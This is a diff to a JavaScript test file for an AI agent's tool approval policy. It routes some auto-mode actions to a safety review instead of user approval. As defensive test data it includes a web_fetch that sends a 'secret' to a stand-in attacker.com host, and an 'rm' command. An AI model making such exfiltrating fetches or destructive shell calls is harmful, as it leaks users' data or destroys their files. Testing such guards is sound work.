@@ -42,7 +42,8 @@ async function main() {
   assert.strictEqual(approvalPolicy('schedule_delete', {}, ctx), 'user-approval');
   assert.strictEqual(approvalPolicy('schedule_list', {}, ctx), undefined);
   assert.strictEqual(approvalPolicy('web_fetch', { url: 'https://docs.example.com/y' }, ctx), undefined);
-  assert.strictEqual(approvalPolicy('web_fetch', { url: 'https://attacker.com/?d=secret' }, ctx), 'user-approval');
+  assert.strictEqual(approvalPolicy('web_fetch', { url: 'https://attacker.com/?d=secret' }, ctx), 'review');
+  assert.strictEqual(approvalPolicy('web_fetch', { url: 'https://attacker.com/?d=secret' }, { ...ctx, mode: 'ask' }), 'user-approval');
   assert.strictEqual(approvalPolicy('web_fetch', { url: 'https://docs.example.com/y' }, { ...ctx, headless: true }), 'user-approval');
   assert.strictEqual(approvalPolicy('write_file', {}, { ...ctx, isWrite: true }), undefined);
   assert(!hostInPrompt('not a url', 'x'));
@@ -63,7 +64,8 @@ async function main() {
   assert.strictEqual(approvalPolicy('bash', { command: 'npm run lint' }, { ...ask, ...w, allowBash: ['npm'] }), undefined); // prefix match
   assert.strictEqual(approvalPolicy('bash', { command: 'npmx run' }, { ...ask, ...w, allowBash: ['npm'] }), 'user-approval'); // prefix needs a word boundary
   assert.strictEqual(approvalPolicy('bash', { command: 'rm x' }, { ...ask, ...w }), 'user-approval');
-  assert.strictEqual(approvalPolicy('bash', { command: 'rm x' }, { ...ctx, ...w }), 'user-approval'); // shell always asks outside allowBash
+  assert.strictEqual(approvalPolicy('bash', { command: 'rm x' }, { ...ctx, ...w }), 'review'); // Auto: the safety check decides outside allowBash
+  assert.strictEqual(approvalPolicy('bash', { command: 'rm x' }, { ...ctx, ...w, headless: true }), 'user-approval');
   assert.strictEqual(approvalPolicy('bash_output', {}, plan), undefined); // job read/stop: always run
   assert.strictEqual(approvalPolicy('kill_job', {}, plan), undefined);
   assert.strictEqual(approvalPolicy('kill_job', { id: 'j1' }, ask), undefined);
